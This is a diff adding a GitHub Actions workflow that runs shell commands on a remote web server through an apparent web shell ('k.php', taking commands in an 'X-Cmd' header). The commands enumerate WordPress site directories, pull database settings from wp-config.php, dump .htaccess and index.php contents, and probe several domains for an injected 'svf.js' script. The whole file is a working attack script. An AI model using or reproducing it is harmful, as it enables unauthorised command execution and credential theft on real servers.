@@ -1,0 +1,20 @@
+name: i25447-inspect2
+on:
+  workflow_dispatch:
+jobs:
+  i:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: inspect2
+        run: |
+          run(){ echo "### $1"; curl -sk --max-time 70 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "echo ==GREP==; grep -rIn 'octopay.kutiwa.com' /home/maninorg/novapod.in /home/maninorg/ranjana.novapod.in /home/maninorg/kekkrokep.maninorg.us 2>/dev/null | head -20"
+          run "echo ==THEMES==; ls -la /home/maninorg/novapod.in/wp-content/themes /home/maninorg/ranjana.novapod.in/wp-content/themes 2>&1; ls -la /home/maninorg/kekkrokep.maninorg.us 2>&1"
+          run "echo ==ACDIRS==; for d in ac.codelulu.com acadmin.codelulu.com acapi.codelulu.com acseller.codelulu.com api-shoplulu.maninorg.com; do echo --- \\\$d; find /home/maninorg/\\\$d -maxdepth 2 -type f; done"
+          run "echo ==ACTIVE==; for p in /home/maninorg/novapod.in /home/maninorg/ranjana.novapod.in; do echo =n \\\$p; grep -E 'DB_NAME|DB_USER|table_prefix|WP_HOME|WP_SITEURL' \\\$p/wp-config.php 2>&1 | head; done"
+          run "echo ==HTACCESS==; cat /home/maninorg/novapod.in/.htaccess; echo ==RANJ==; cat /home/maninorg/ranjana.novapod.in/.htaccess 2>&1"
+          run "echo ==TEST3TAIL==; tail -8 /home/maninorg/test3.maninorg.com/index.php; echo ==PHPVER==; /usr/local/bin/php -v 2>&1 | head -2"
+          echo ==REDIRFOLLOW==
+          for h in novapod.in ranjana.novapod.in kekkrokep.maninorg.us ac.codelulu.com api-shoplulu.maninorg.com; do echo "--- $h"; curl -skL --max-time 25 -o /tmp/r.html -w 'final=%{url_effective} code=%{http_code} bytes=%{size_download}\n' --resolve "$h:443:167.235.12.115" --resolve "www.$h:443:167.235.12.115" "https://$h/"; grep -o -m1 '<title[^>]*>[^<]*' /tmp/r.html | head -1; grep -c svf.js /tmp/r.html; done
+          echo ==END==
